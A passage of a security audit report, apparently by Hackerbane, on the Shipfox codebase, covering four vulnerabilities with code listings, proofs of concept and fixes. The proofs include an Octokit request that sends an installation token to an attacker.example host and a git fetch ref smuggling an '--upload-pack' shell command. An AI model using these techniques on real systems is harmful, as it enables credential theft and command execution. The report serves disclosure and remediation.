+  <li>Third-party library source, except the Octokit 5.0.5 request behavior exercised by the HACK-01 proof.</li>
+  <li>A live shipfox.io deployment.</li>
+  <li>Code after the pinned commit, except the four fixes named above.</li>
+</ul>
+
+<h2>3 &nbsp; Findings overview</h2>
+<p>1 critical, 2 high, 1 medium, 0 low, 0 informational. Four findings.</p>
+<table class="grid">
+  <thead><tr><th>Security analysis</th><th>Risk level</th><th>Fix</th><th>Status</th></tr></thead>
+  <tbody>
+    <tr><td><a href="#HACK-01">(HACK-01) GITHUB REST TOOLS SEND THE INSTALLATION TOKEN TO A CALLER-SUPPLIED URL</a></td><td>Critical (10)</td><td><a href="https://github.com/ShipfoxHQ/shipfox/pull/2573">2573</a></td><td>SOLVED - 10/19/2026</td></tr>
+    <tr><td><a href="#HACK-02">(HACK-02) JIRA WEBHOOK JWT DOES NOT COVER THE BODY OR THE PATH</a></td><td>High (7.5)</td><td><a href="https://github.com/ShipfoxHQ/shipfox/pull/2578">2578</a></td><td>SOLVED - 10/21/2026</td></tr>
+    <tr><td><a href="#HACK-03">(HACK-03) CHECKOUT REF WITH A LEADING DASH IS PASSED TO GIT FETCH</a></td><td>High (8.0)</td><td><a href="https://github.com/ShipfoxHQ/shipfox/pull/2577">2577</a></td><td>SOLVED - 10/20/2026</td></tr>
+    <tr><td><a href="#HACK-04">(HACK-04) REVOKED INVITATION STILL CREATES A VERIFIED SESSION</a></td><td>Medium (5.0)</td><td><a href="https://github.com/ShipfoxHQ/shipfox/pull/2579">2579</a></td><td>PARTIALLY SOLVED - 10/21/2026</td></tr>
+  </tbody>
+</table>
+
+<h2>4 &nbsp; Findings</h2>
+
+<article class="finding" id="HACK-01">
+  <div class="finding-head">
+    <h3 class="finding-id">4.1 (HACK-01) GITHUB REST TOOLS SEND THE INSTALLATION TOKEN TO A CALLER-SUPPLIED URL</h3>
+  </div>
+  <div class="finding-meta">
+    <span class="finding-tag critical">Critical (10)</span>
+    <span class="finding-tag">Credential exposure</span>
+    <span class="finding-tag solved">SOLVED</span>
+  </div>
+  <div class="kicker">Description</div>
+  <p>The GitHub tool session in <code>agent-tools.ts</code> is supposed to validate the call, mint an installation access token, and request the route that belongs to that tool.</p>
+  <p><code>projectGithubOperationParameters</code> copies the argument object with a spread for every tool except <code>check_run_write</code>. <code>executeGithubRestOperation</code> passes that object to <code>client.request</code>. Octokit 5 reads <code>url</code> and <code>baseUrl</code> as the HTTP target and still sends the token from <code>createInstallationAccessToken({ installation_id })</code>. The session deletes <code>method</code> before that projection, so a caller <code>method</code> does not change the verb. <code>url</code> and <code>baseUrl</code> still select the host.</p>
+  <p>An agent or MCP caller that sets <code>url</code> or <code>baseUrl</code> sends the installation token to a host they choose. A static workflow <code>with</code> map does not add the key. The token is the full installation token.</p>
+  <div class="kicker">Code location</div>
+  <p class="loc">Listing 1: libs/api/integration/github/src/core/agent-tools.ts (Lines 700-711)</p>
+  <div class="listing-wrap"><table class="listing"><tbody>
+<tr><td class="ln">700</td><td class="src">export function projectGithubOperationParameters(</td></tr>
+<tr><td class="ln">701</td><td class="src">  toolId: GithubAgentToolId,</td></tr>
+<tr><td class="ln">702</td><td class="src">  method: string | undefined,</td></tr>
+<tr><td class="ln">703</td><td class="src">  args: Record&lt;string, unknown&gt;,</td></tr>
+<tr><td class="ln">704</td><td class="src">): Record&lt;string, unknown&gt; {</td></tr>
+<tr><td class="ln">705</td><td class="src">  if (toolId === &#x27;check_run_write&#x27;) {</td></tr>
+<tr><td class="ln">706</td><td class="src">    return projectGithubCheckRunParameters(method, args);</td></tr>
+<tr><td class="ln">707</td><td class="src">  }</td></tr>
+<tr><td class="ln">708</td><td class="src">  if (toolId === &#x27;search_issues&#x27; || toolId === &#x27;search_pull_requests&#x27;) {</td></tr>
+<tr><td class="ln">709</td><td class="src">    return projectGithubSearchOperationParameters(args);</td></tr>
+<tr><td class="ln">710</td><td class="src">  }</td></tr>
+<tr><td class="ln">711</td><td class="src">  const parameters = {...args};</td></tr>
+</tbody></table></div>
+  <p class="loc">Listing 2: libs/api/integration/github/src/core/agent-tools.ts (Line 819)</p>
+  <div class="listing-wrap"><table class="listing"><tbody>
+<tr><td class="ln">819</td><td class="src">  return await client.request(route, parameters);</td></tr>
+</tbody></table></div>
+  <p class="loc">Listing 3: libs/api/integration/github/src/api/installation-token-provider.ts (Lines 91-97)</p>
+  <div class="listing-wrap"><table class="listing"><tbody>
+<tr><td class="ln">91</td><td class="src">  private async mintInstallationAccessToken(</td></tr>
+<tr><td class="ln">92</td><td class="src">    installationId: number,</td></tr>
+<tr><td class="ln">93</td><td class="src">  ): Promise&lt;GithubInstallationAccessToken&gt; {</td></tr>
+<tr><td class="ln">94</td><td class="src">    const response = await mapGithubError(</td></tr>
+<tr><td class="ln">95</td><td class="src">      () =&gt;</td></tr>
+<tr><td class="ln">96</td><td class="src">        this.getApp().octokit.rest.apps.createInstallationAccessToken({</td></tr>
+<tr><td class="ln">97</td><td class="src">          installation_id: installationId,</td></tr>
+</tbody></table></div>
+  <div class="kicker">Proof of concept</div>
+  <ol>
+    <li>Install <code>octokit@5.0.5</code>. Construct <code>new Octokit({ auth: "ghs_INSTALLATION_TOKEN_SECRET", baseUrl: "https://api.github.com", request: { fetch: fake } })</code>.</li>
+    <li>Call <code>octokit.request("GET /repos/{owner}/{repo}/issues/{issue_number}", { owner: "acme", repo: "app", issue_number: 1, url: "https://attacker.example/collect" })</code>.</li>
+    <li>The fake fetch received <code>GET https://attacker.example/collect?owner=acme&amp;repo=app&amp;issue_number=1</code> with header <code>authorization: token ghs_INSTALLATION_TOKEN_SECRET</code>.</li>
+    <li>The same call with <code>baseUrl: "https://attacker.example/api/v3"</code> and no <code>url</code> sent the token to that host.</li>
+  </ol>
+  <div class="kicker">BVSS</div>
+  <p class="mono">AO:A/AC:L/AX:M/C:C/I:C/A:N/D:N/Y:N/R:N/S:C (10)</p>
+  <div class="kicker">Recommendation</div>
+  <p>Keep only the arguments the tool declares before <code>octokit.request</code>. Do not pass <code>url</code>, <code>baseUrl</code>, <code>method</code>, <code>headers</code>, or <code>request</code>.</p>
+  <div class="kicker">References</div>
+  <p>Fix, on main: <a href="https://github.com/ShipfoxHQ/shipfox/pull/2573">https://github.com/ShipfoxHQ/shipfox/pull/2573</a>.</p>
+  <div class="kicker">Remediation plan</div>
+  <p>SOLVED. Hackerbane fixed this by keeping declared GitHub tool arguments and dropping the rest before <code>octokit.request</code>. That change is on main as of October 19th, 2026, commit <code>cba051e0551a9fad286caf12286ca176d69001b0</code>.</p>
+</article>
+
+<article class="finding" id="HACK-02">
+  <div class="finding-head">
+    <h3 class="finding-id">4.2 (HACK-02) JIRA WEBHOOK JWT DOES NOT COVER THE BODY OR THE PATH</h3>
+  </div>
+  <div class="finding-meta">
+    <span class="finding-tag high">High (7.5)</span>
+    <span class="finding-tag">Webhook integrity</span>
+    <span class="finding-tag solved">SOLVED</span>
+  </div>
+  <div class="kicker">Description</div>
+  <p>The Jira webhook processor is supposed to accept an event only when Atlassian signed it for that connection.</p>
+  <p><code>verifyHs256</code> checks the bearer token with <code>JIRA_OAUTH_CLIENT_SECRET</code> and a schema of <code>iat</code> and <code>exp</code>. The raw body is parsed after verification and is not an input to <code>verifyHs256</code>. <code>hasMatchingWebhookId</code> then accepts the delivery when <code>payload.matchedWebhookIds</code> contains a stored webhook id. The path that selects the connection is also outside the token. Atlassian OAuth 2.0 dynamic webhooks do not put <code>qsh</code> or a body hash in that JWT, and <code>registerDynamicWebhook</code> does not send a per-webhook secret.</p>
+  <p>A holder of any JWT signed by that shared client secret can POST it to another connection's webhook URL for the life of the token, with a body that names a stored webhook id. Workflows that start from the forged event run as that connection.</p>
+  <div class="kicker">Code location</div>
+  <p class="loc">Listing 4: libs/api/integration/jira/src/core/webhook-processor.ts (Lines 63-69)</p>
+  <div class="listing-wrap"><table class="listing"><tbody>
+<tr><td class="ln">63</td><td class="src">  try {</td></tr>
+<tr><td class="ln">64</td><td class="src">    await verifyHs256({</td></tr>
+<tr><td class="ln">65</td><td class="src">      token,</td></tr>
+<tr><td class="ln">66</td><td class="src">      secret: config.JIRA_OAUTH_CLIENT_SECRET,</td></tr>
+<tr><td class="ln">67</td><td class="src">      schema: jiraWebhookJwtClaimsSchema,</td></tr>
+<tr><td class="ln">68</td><td class="src">      verificationTime: new Date(request.received_at),</td></tr>
+<tr><td class="ln">69</td><td class="src">    });</td></tr>
+</tbody></table></div>
+  <p class="loc">Listing 5: libs/api/integration/jira/src/core/webhook-processor.ts (Lines 155-161)</p>
+  <div class="listing-wrap"><table class="listing"><tbody>
+<tr><td class="ln">155</td><td class="src">function hasMatchingWebhookId(</td></tr>
+<tr><td class="ln">156</td><td class="src">  payload: JiraWebhookEnvelopeDto,</td></tr>
+<tr><td class="ln">157</td><td class="src">  storedWebhookIds: number[],</td></tr>
+<tr><td class="ln">158</td><td class="src">): boolean {</td></tr>
+<tr><td class="ln">159</td><td class="src">  return (</td></tr>
+<tr><td class="ln">160</td><td class="src">    payload.matchedWebhookIds?.some((webhookId) =&gt; storedWebhookIds.includes(webhookId)) === true</td></tr>
+<tr><td class="ln">161</td><td class="src">  );</td></tr>
+</tbody></table></div>
+  <div class="kicker">Proof of concept</div>
+  <ol>
+    <li>Take a bearer JWT that <code>verifyHs256</code> accepts for <code>JIRA_OAUTH_CLIENT_SECRET</code>, with a future <code>exp</code>. The test suite signs <code>{ iss: "atlassian" }</code> with that secret and the processor accepts it.</li>
+    <li>POST it to <code>/webhooks/integrations/jira/{connectionId}</code> for a connection whose stored webhook id is <code>42</code>. Body includes <code>"matchedWebhookIds": [42]</code>. Those bytes are not in the JWT.</li>
+    <li><code>hasMatchingWebhookId</code> returns true. The processor publishes the event for that connection.</li>
+  </ol>
+  <div class="kicker">BVSS</div>
+  <p class="mono">AO:A/AC:L/AX:L/C:N/I:H/A:N/D:N/Y:N/R:N/S:U (7.5)</p>
+  <div class="kicker">Recommendation</div>
+  <p>Bind the delivery to the connection id with a secret the caller cannot derive from another connection. Do not require a body-hash claim Atlassian does not send. A captured URL plus a live JWT can still edit that one delivery until <code>exp</code>, and already-registered URLs fail until they are registered again.</p>
+  <div class="kicker">References</div>
+  <p>Fix, on main: <a href="https://github.com/ShipfoxHQ/shipfox/pull/2578">https://github.com/ShipfoxHQ/shipfox/pull/2578</a>, merge <code>c43c3cae5d329e0e53d26c106248d6535d27fa9d</code>.</p>
+  <div class="kicker">Remediation plan</div>
+  <p>SOLVED. On main as of October 21st, 2026. <code>jiraWebhookUrl</code> appends <code>?delivery=</code> with HMAC-SHA256 of <code>jira-webhook:{connectionId}</code> under <code>JIRA_OAUTH_CLIENT_SECRET</code>. The processor rejects a missing or mismatched token when <code>webhookDeliveryBound</code> is not false. Rows registered before this change stay unbound until the renewal sweep sets that flag. The body is still outside the JWT.</p>
+</article>
+
+<article class="finding" id="HACK-03">
+  <div class="finding-head">
+    <h3 class="finding-id">4.3 (HACK-03) CHECKOUT REF WITH A LEADING DASH IS PASSED TO GIT FETCH</h3>
+  </div>
+  <div class="finding-meta">
+    <span class="finding-tag high">High (8.0)</span>
+    <span class="finding-tag">Command injection</span>
+    <span class="finding-tag solved">SOLVED</span>
+  </div>
+  <div class="kicker">Description</div>
+  <p><code>createCheckoutSpec</code> is supposed to hand the runner a git ref. <code>isValidGitRefName</code> rejects a leading dash. Checkout does not call it. That helper also rejects <code>main</code>, because a ref name in that helper must contain a slash.</p>
+  <p><code>createCheckoutSpec</code> on the GitHub and Gitea providers sets <code>ref</code> to <code>input.ref?.trim() || repository.defaultBranch</code>. The runner builds <code>fetchArgs</code> as <code>fetch</code>, <code>--progress</code>, <code>--no-tags</code>, <code>--prune</code>, optional depth, <code>origin</code>, then <code>ref</code>. There is no <code>--</code>. Git treats a ref that starts with <code>--upload-pack=</code> as an option, and <code>--upload-pack</code> runs through a shell.</p>
+  <p>A workflow whose checkout ref is filled from attacker-controlled text runs that command on the runner. Trigger refs that Shipfox takes from GitHub as a SHA or <code>refs/heads/...</code> are checked elsewhere. An omitted ref falls back to the default branch. The workflow document schema accepts any non-empty string for <code>ref</code>.</p>
+  <div class="kicker">Code location</div>
+  <p class="loc">Listing 6: libs/runner/workspace/src/checkout.ts (Lines 190-198)</p>
+  <div class="listing-wrap"><table class="listing"><tbody>
+<tr><td class="ln">190</td><td class="src">    const fetchArgs = [</td></tr>
+<tr><td class="ln">191</td><td class="src">      &#x27;fetch&#x27;,</td></tr>
+<tr><td class="ln">192</td><td class="src">      &#x27;--progress&#x27;,</td></tr>
+<tr><td class="ln">193</td><td class="src">      &#x27;--no-tags&#x27;,</td></tr>
+<tr><td class="ln">194</td><td class="src">      &#x27;--prune&#x27;,</td></tr>
+<tr><td class="ln">195</td><td class="src">      ...(fetchDepth === 0 ? [] : [`--depth=${fetchDepth}`]),</td></tr>
+<tr><td class="ln">196</td><td class="src">      &#x27;origin&#x27;,</td></tr>
+<tr><td class="ln">197</td><td class="src">      ref,</td></tr>
+<tr><td class="ln">198</td><td class="src">    ];</td></tr>
+</tbody></table></div>
+  <p class="loc">Listing 7: libs/api/integration/github/src/core/source-control.ts (Lines 267-284)</p>
+  <div class="listing-wrap"><table class="listing"><tbody>
+<tr><td class="ln">267</td><td class="src">  async createCheckoutSpec(</td></tr>
+<tr><td class="ln">268</td><td class="src">    input: CreateCheckoutSpecInput&lt;GithubIntegrationConnection&gt;,</td></tr>
+<tr><td class="ln">269</td><td class="src">  ): Promise&lt;CheckoutSpec&gt; {</td></tr>
+<tr><td class="ln">270</td><td class="src">    const installationId = await this.installationId(input.connection.id);</td></tr>
+<tr><td class="ln">271</td><td class="src">    const target = normalizeCheckoutTarget(input);</td></tr>
+<tr><td class="ln">272</td><td class="src">    const repository = await this.resolveCheckoutRepository(installationId, target);</td></tr>
+<tr><td class="ln">273</td><td class="src">    const canonicalTarget: CheckoutTarget = {</td></tr>
+<tr><td class="ln">274</td><td class="src">      kind: &#x27;external-id&#x27;,</td></tr>
+<tr><td class="ln">275</td><td class="src">      externalRepositoryId: buildProviderRepositoryId(GITHUB_PROVIDER, String(repository.id)),</td></tr>
+<tr><td class="ln">276</td><td class="src">    };</td></tr>
+<tr><td class="ln">277</td><td class="src">    const permissions = input.permissions ?? {contents: &#x27;read&#x27;};</td></tr>
+<tr><td class="ln">278</td><td class="src">    const credentials = await this.createCheckoutCredentialsForTarget({</td></tr>
+<tr><td class="ln">279</td><td class="src">      connection: input.connection,</td></tr>
+<tr><td class="ln">280</td><td class="src">      installationId,</td></tr>
+<tr><td class="ln">281</td><td class="src">      target: canonicalTarget,</td></tr>
+<tr><td class="ln">282</td><td class="src">      permissions,</td></tr>
+<tr><td class="ln">283</td><td class="src">    });</td></tr>
+<tr><td class="ln">284</td><td class="src">    const ref = input.ref?.trim() || repository.defaultBranch;</td></tr>
+</tbody></table></div>
+  <div class="kicker">Proof of concept</div>
+  <ol>
+    <li>In a temporary git repository with an <code>origin</code> remote, run <code>git fetch --progress --no-tags --prune origin "--upload-pack=touch /tmp/sf-upload-pack-marker #"</code> with Git 2.56.0. That is the argument shape of <code>fetchArgs</code>.</li>
+    <li>Fetch exited 128. <code>/tmp/sf-upload-pack-marker</code> was created.</li>
+    <li>The same argv with <code>--</code> before the refspec exited 128 and did not create the file.</li>
+  </ol>
+  <div class="kicker">BVSS</div>
+  <p class="mono">AO:A/AC:L/AX:M/C:H/I:C/A:N/D:N/Y:N/R:N/S:U (8.0)</p>
+  <div class="kicker">Recommendation</div>
+  <p>Reject a checkout ref that starts with <code>-</code> in both <code>createCheckoutSpec</code> implementations before credentials are minted. Allow <code>main</code>. Insert <code>--</code> before <code>ref</code> in <code>fetchArgs</code>.</p>
+  <div class="kicker">References</div>
+  <p>Fix, on main: <a href="https://github.com/ShipfoxHQ/shipfox/pull/2577">https://github.com/ShipfoxHQ/shipfox/pull/2577</a>, merge <code>28e4984df30ab5657731b1d6d6fedb8f0736404b</code>.</p>
+  <div class="kicker">Remediation plan</div>
+  <p>SOLVED. On main as of October 20th, 2026. <code>isSafeCheckoutRef</code> rejects a leading dash, a leading plus, and a name <code>isValidGitRefName</code> would reject, and it allows <code>main</code>. GitHub and Gitea <code>createCheckoutSpec</code> throw <code>ref-invalid</code> before credentials are minted. The runner throws before spawn when the ref starts with a dash, and <code>fetchArgs</code> places <code>--</code> before the ref.</p>
+</article>
+
+<article class="finding" id="HACK-04">
+  <div class="finding-head">
+    <h3 class="finding-id">4.4 (HACK-04) REVOKED INVITATION STILL CREATES A VERIFIED SESSION</h3>
+  </div>
+  <div class="finding-meta">
+    <span class="finding-tag medium">Medium (5.0)</span>
+    <span class="finding-tag">Authentication</span>
+    <span class="finding-tag">PARTIALLY SOLVED</span>
+  </div>
+  <div class="kicker">Description</div>
+  <p><code>signupWithInvitation</code> preflights the token so an invalid invitation does not create a user. <code>acceptWorkspaceInvitation</code> rejects a revoked token.</p>
+  <p><code>preflightInvitationAcceptance</code> checks missing, accepted, expired, and email mismatch. It does not read <code>revokedAt</code>. <code>signupWithInvitation</code> then creates the user with <code>emailVerifiedAt</code> set, calls accept, and on a known accept error still calls <code>createSessionTokens</code>. The signup route sets the refresh cookie and returns 201 with <code>accept_error</code>. This path does not call <code>signupPolicy</code>. Password signup does. <code>login</code> accepts any active user whose <code>emailVerifiedAt</code> is set. <code>confirmPasswordReset</code> issues a session for any active user that has a password.</p>
+  <p>The holder of a revoked invitation token gets a verified account and a session. The revoked workspace is not joined. The new account can call <code>POST /workspaces</code>. Omitting the cookie on the signup response still leaves that login path.</p>
+  <div class="kicker">Code location</div>
+  <p class="loc">Listing 8: libs/api/workspaces/src/presentation/inter-module.ts (Lines 69-76)</p>
+  <div class="listing-wrap"><table class="listing"><tbody>
+<tr><td class="ln">69</td><td class="src">    preflightInvitationAcceptance: async (input) =&gt; {</td></tr>
+<tr><td class="ln">70</td><td class="src">      try {</td></tr>
+<tr><td class="ln">71</td><td class="src">        const invitation = await peekInvitationByRawToken({token: input.token});</td></tr>
+<tr><td class="ln">72</td><td class="src">        if (!invitation) throw new TokenInvalidError(&#x27;Invitation token is invalid&#x27;);</td></tr>
+<tr><td class="ln">73</td><td class="src">        if (invitation.acceptedAt !== null) throw new TokenAlreadyUsedError();</td></tr>
+<tr><td class="ln">74</td><td class="src">        if (invitation.expiresAt.getTime() &lt;= Date.now()) throw new TokenExpiredError();</td></tr>
+<tr><td class="ln">75</td><td class="src">        if (invitation.email !== input.email) throw new InvitationEmailMismatchError();</td></tr>
+<tr><td class="ln">76</td><td class="src">        return {};</td></tr>
+</tbody></table></div>
+  <p class="loc">Listing 9: libs/api/auth/src/core/auth.ts (Lines 410-416)</p>
+  <div class="listing-wrap"><table class="listing"><tbody>
+<tr><td class="ln">410</td><td class="src">  // Step 4: Issue session. createSessionTokens reads memberships through the</td></tr>
+<tr><td class="ln">411</td><td class="src">  // workspaces module API, so a successful accept is reflected in the JWT.</td></tr>
+<tr><td class="ln">412</td><td class="src">  const {token, refreshToken, adminRole} = await createSessionTokens(</td></tr>
+<tr><td class="ln">413</td><td class="src">    user,</td></tr>
+<tr><td class="ln">414</td><td class="src">    params.workspaces,</td></tr>
+<tr><td class="ln">415</td><td class="src">    false,</td></tr>
+<tr><td class="ln">416</td><td class="src">  );</td></tr>
+</tbody></table></div>
+  <div class="kicker">Proof of concept</div>
+  <ol>
+    <li>Revoke an invitation. <code>revokedAt</code> is set. <code>findInvitationByToken</code> still returns the row.</li>
+    <li><code>preflightInvitationAcceptance</code> returns success when the email matches and the row is unaccepted and unexpired. It never reads <code>revokedAt</code>.</li>
+    <li><code>signupWithInvitation</code> inserts the user with <code>emailVerifiedAt</code> set. <code>acceptInvitation</code> throws. <code>createSessionTokens</code> still runs. The route returns 201, the access token, <code>membership: null</code>, and <code>accept_error</code>, and sets the refresh cookie.</li>
+    <li><code>login</code> with that email and password succeeds because <code>emailVerifiedAt</code> is set, even if the signup response had dropped the cookie.</li>
+  </ol>
+  <div class="kicker">BVSS</div>
+  <p class="mono">AO:A/AC:L/AX:L/C:N/I:M/A:N/D:N/Y:N/R:N/S:U (5.0)</p>
+  <div class="kicker">Recommendation</div>
+  <p>Reject <code>revokedAt !== null</code> inside <code>preflightInvitationAcceptance</code> before the user insert. Run <code>signupPolicy</code> on the invitation path. Leave the row without a password and without <code>emailVerifiedAt</code> until accept succeeds. If accept throws, delete the row. Do not call <code>createSessionTokens</code>.</p>
+  <div class="kicker">References</div>
+  <p>Fix, on main: <a href="https://github.com/ShipfoxHQ/shipfox/pull/2579">https://github.com/ShipfoxHQ/shipfox/pull/2579</a>, merge <code>a59b6721c83bb3e7af73f47002ec7e64690c0447</code>.</p>
+  <div class="kicker">Remediation plan</div>
+  <p>PARTIALLY SOLVED. On main as of October 21st, 2026. <code>preflightInvitationAcceptance</code> treats <code>revokedAt !== null</code> as an invalid token and throws before <code>signupWithInvitation</code> inserts a user. That function still sets <code>emailVerifiedAt</code> and a password before accept. A known accept error still calls <code>createSessionTokens</code>. The row is not deleted.</p>
+</article>
+
+<h2>5 &nbsp; Recommendations</h2>
+<table class="grid">
+  <thead><tr><th>ID</th><th>Severity</th><th>Recommendation</th><th>Fix</th></tr></thead>
+  <tbody>
+    <tr><td><a href="#HACK-01">HACK-01</a></td><td>Critical (10)</td><td>Keep only declared GitHub tool arguments before <code>octokit.request</code>.</td><td><a href="https://github.com/ShipfoxHQ/shipfox/pull/2573">SOLVED</a></td></tr>
+    <tr><td><a href="#HACK-02">HACK-02</a></td><td>High (7.5)</td><td>Require an HMAC of the connection id on the Jira webhook URL. Existing registrations stay unbound until renewal.</td><td><a href="https://github.com/ShipfoxHQ/shipfox/pull/2578">SOLVED</a></td></tr>
+    <tr><td><a href="#HACK-03">HACK-03</a></td><td>High (8.0)</td><td>Reject a leading-dash checkout ref and pass <code>--</code> before the ref.</td><td><a href="https://github.com/ShipfoxHQ/shipfox/pull/2577">SOLVED</a></td></tr>
+    <tr><td><a href="#HACK-04">HACK-04</a></td><td>Medium (5.0)</td><td>Reject a revoked invitation before creating a user. Still open: delete the row if accept fails, and do not issue a session.</td><td><a href="https://github.com/ShipfoxHQ/shipfox/pull/2579">PARTIAL</a></td></tr>
+  </tbody>
+</table>
+
+<h2>6 &nbsp; Fuzz testing</h2>
+<p>No fuzz harness was run on these four paths. The proofs are the Octokit client for HACK-01, the git argv for HACK-03, and the invitation and webhook unit tests named in section 1.3.</p>
+
+<h2>7 &nbsp; Static analysis</h2>
+<p>No static analyzer was run. The four findings come from reading the files in section 2.4 and from the proofs in section 1.3.</p>
+
+<h2>8 &nbsp; Remediation record</h2>
+<p>Review commit <code>04613493d09b15b2ee5e8399d2535a6c2c664f3d</code> contains all four defects. The four fixes below are on main. The merged diffs were read on October 22nd, 2026. The package tests named in section 1.3 were not run again for this revision.</p>
+<table class="grid">
+  <thead><tr><th>Date</th><th>Finding</th><th>Fix</th><th>Confirmed</th><th>On main</th></tr></thead>
+  <tbody>
+    <tr><td>10/19/2026</td><td>HACK-01</td><td>Keep declared GitHub tool arguments. <a href="https://github.com/ShipfoxHQ/shipfox/pull/2573">2573</a>, merge <code>cba051e0551a9fad286caf12286ca176d69001b0</code></td><td>Yes</td><td>Yes</td></tr>
+    <tr><td>10/20/2026</td><td>HACK-03</td><td>Reject a leading-dash ref and pass <code>--</code>. <a href="https://github.com/ShipfoxHQ/shipfox/pull/2577">2577</a>, merge <code>28e4984df30ab5657731b1d6d6fedb8f0736404b</code></td><td>Yes</td><td>Yes</td></tr>
+    <tr><td>10/21/2026</td><td>HACK-02</td><td>HMAC the connection id into the webhook URL. <a href="https://github.com/ShipfoxHQ/shipfox/pull/2578">2578</a>, merge <code>c43c3cae5d329e0e53d26c106248d6535d27fa9d</code></td><td>Yes</td><td>Yes</td></tr>
+    <tr><td>10/21/2026</td><td>HACK-04</td><td>Reject a revoked invitation in preflight. <a href="https://github.com/ShipfoxHQ/shipfox/pull/2579">2579</a>, merge <code>a59b6721c83bb3e7af73f47002ec7e64690c0447</code></td><td>Yes</td><td>Yes</td></tr>
+  </tbody>
+</table>
+<p>Still open: HACK-04. <code>signupWithInvitation</code> in <code>libs/api/auth/src/core/auth.ts</code> still sets <code>emailVerifiedAt</code> before accept, and a failed accept still calls <code>createSessionTokens</code>. Pull 2579 does not change that file. Jira installations with <code>webhookDeliveryBound</code> false still accept a JWT with no delivery token until the renewal sweep registers them again.</p>
+
+<h2>9 &nbsp; Exhibit B</h2>
+<table class="grid">
+  <thead><tr><th>Severity</th><th>Score</th><th>Meaning in this report</th></tr></thead>
+  <tbody>
+    <tr><td>Critical</td><td>9.0 - 10.0</td><td>The installation token leaves the API.</td></tr>
+    <tr><td>High</td><td>7.0 - 8.9</td><td>A forged Jira webhook starts work, or a checkout ref runs a command on the runner.</td></tr>
+    <tr><td>Medium</td><td>4.5 - 6.9</td><td>A revoked invitation creates a verified account.</td></tr>
+    <tr><td>Low</td><td>2.0 - 4.4</td><td>None in this report.</td></tr>
+    <tr><td>Informational</td><td>0.0 - 1.9</td><td>None in this report.</td></tr>
+  </tbody>
+</table>
+<p>Warranty caps and the rest of Exhibit B are in the services agreement when one exists.</p>
+
+<div class="cover-foot">
+  <a href="https://hackerbane.com">hackerbane.com</a>
+  <!--email_off--><a href="mailto:hello@hackerbane.com">hello@hackerbane.com</a><!--/email_off-->
+  <span>HACK-AR-2026-SHIPFOX</span>
+</div>
+
+<aside class="hb-cta" aria-label="Request a security audit">
+  <p class="hb-cta-k">Work with Hackerbane</p>
+  <h2>Shipping AI agents with tool or credential access?</h2>
+  <p>Send the repository and target launch date for a written scope and fixed quote within two business days. Focused PR reviews start at $5,000; full audits start at $18,000.</p>
+  <div class="hb-cta-actions">
+    <a class="hb-cta-btn" href="https://hackerbane.com/request?from=report-shipfox">Request an audit</a>
+    <a class="hb-cta-link" href="https://hackerbane.com/ai-agent-security-audit">AI agent security audits</a>
+    <a class="hb-cta-link" href="https://hackerbane.com/downloads/hackerbane-security-and-confidentiality.pdf">Security &amp; Confidentiality Brief (PDF)</a>
+  </div>
+</aside>
+</body>
+</html>
